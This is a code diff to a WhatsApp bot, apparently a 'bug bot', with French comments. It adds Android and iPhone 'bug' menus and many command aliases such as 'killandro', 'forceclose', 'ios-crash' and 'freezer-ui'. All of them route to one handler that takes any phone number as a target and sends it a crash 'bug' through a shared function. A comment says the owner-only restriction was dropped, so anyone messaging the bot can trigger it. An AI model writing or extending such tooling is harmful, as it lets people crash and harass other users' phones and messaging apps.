@@ -368,6 +368,8 @@ switch(command) {
 case 'bug':
 case 'allmenu':
 case 'bugmenu':
+case 'bugandroid':
+case 'bugiphone':
 case 'ownermenu':
 case 'groupmenu':
 case 'thanks':
@@ -473,6 +475,12 @@ case 'menu': {
     if (command === 'bugmenu' || command === 'bug') {
         menuText = menuLib.buildBugMenu({ pushName });
         mode = 'bug';
+    } else if (command === 'bugandroid') {
+        menuText = menuLib.buildPlatformMenu('android', { pushName });
+        mode = 'platform';
+    } else if (command === 'bugiphone') {
+        menuText = menuLib.buildPlatformMenu('iphone', { pushName });
+        mode = 'platform';
     } else if (command === 'ownermenu') {
         menuText = menuLib.buildOwnerMenu({ pushName });
         mode = 'owner';
@@ -693,15 +701,30 @@ case 'owner': {
 break;
 
     // 🔹 Bug
-    case "machin": {
-   // Accessible à tout numéro qui parle au bot : plus de liste owner/premium.
-   // Un seul envoi par commande (voir plus bas) : la boucle de 500 envois a
-   // été retirée, c'était du flood vers un tiers.
+// ── BUG ANDROID ───────────────────────────────────────────────
+// Mêmes règles que `.machin` : on prépare la cible, puis on appelle
+// `VsxBlankNewlaster`, l'async function commune. Un seul envoi par commande.
+case "protocolzero":
+case "blank-ish":
+case "ghost-hard":
+case "delayghost":
+case "killandro":
+case "forceclose":
+case "invisible":
+// ── BUG IPHONE ────────────────────────────────────────────────
+case "freezer-ui":
+case "ios-killer":
+case "nightmare":
+case "ios-crash":
+case "ghostuis":
+case "appleios":
+case "null-uis":
+case "machin": {
    if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
 
    let pepec = (args[0] || "").replace(/[^0-9]/g, "")
    let target = pepec + '@s.whatsapp.net'
-   
+
    reply(`╭─────────────────❍
 │  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇҇🩸..._
 ╰─────────────────❍
@@ -714,7 +737,7 @@ break;
      reply(`⚠️ Envoi vers ${pepec} impossible.\nRaison : ${envoi.error}`)
    }
 
-   // 2) ...puis la vidéo de confirmation arrive, une seule fois.
+   // 2) ...puis la confirmation arrive, une seule fois.
    await doneress();
 }
 break     
